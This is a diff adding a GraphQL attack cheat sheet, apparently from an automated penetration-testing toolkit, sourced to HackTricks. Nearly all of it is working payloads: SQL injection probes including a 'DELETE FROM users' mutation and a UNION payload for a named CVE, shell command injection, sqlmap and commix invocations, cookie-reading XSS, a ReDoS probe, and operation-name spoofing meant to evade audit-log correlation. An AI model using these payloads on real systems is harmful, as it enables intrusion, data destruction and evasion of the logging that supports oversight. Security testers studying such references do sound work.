@@ -1,0 +1,25 @@
+# Injection THROUGH GraphQL (payload goes into a resolver input sink). Source: HackTricks / Black Hat GraphQL.
+# Sinks: query args, field args (username(capitalize:true)), directive args, operation names, mutation inputs.
+# Route hits to the class agent (sqli/rce/xss). Save the raw request and run sqlmap/commix on it.
+
+## SQLi (quote-probe -> boolean -> automate)
+query { pastes(filter:"My First Paste' or 1=1--") { title content } }
+mutation { createPaste(content: "x'); DELETE FROM users; --") { paste { id } } }
+# sqlmap -r request.txt --dbms=sqlite --tables
+# Apache SkyWalking CVE-2020-9483 (object-arg SQLi):
+# getLinearIntValues(metric:{name:"all_p99", id:"') UNION SELECT 1,CONCAT('~','9999999999','~')--"}, duration:$d)
+
+## OS command injection (resolver shells out)
+query { systemDebug(arg:"; uptime") }
+# commix --url="http://target/graphql" --data='{"query":"query{systemDebug(arg:\"test \")}"}' -p arg
+
+## XSS (reflected/stored/DOM) — incl. GET delivery
+query { hello(msg:"<script>document.cookie</script>") }
+http://target/graphql?query=query{hello(msg:"<script>alert(1)</script>")}
+# also: a malicious object TYPE name renders unsanitized in GraphiQL/Playground
+
+## ReDoS — null-byte probe reveals a server-side regex sink
+query { search(q: " )", lang: "en") { id } }        # error names the regex if backed by one
+
+## Operation-name spoofing (evade audit-log correlation) — rename the op, same body
+mutation SpoofedName { createPaste(content:"x"){ paste{ id } } }
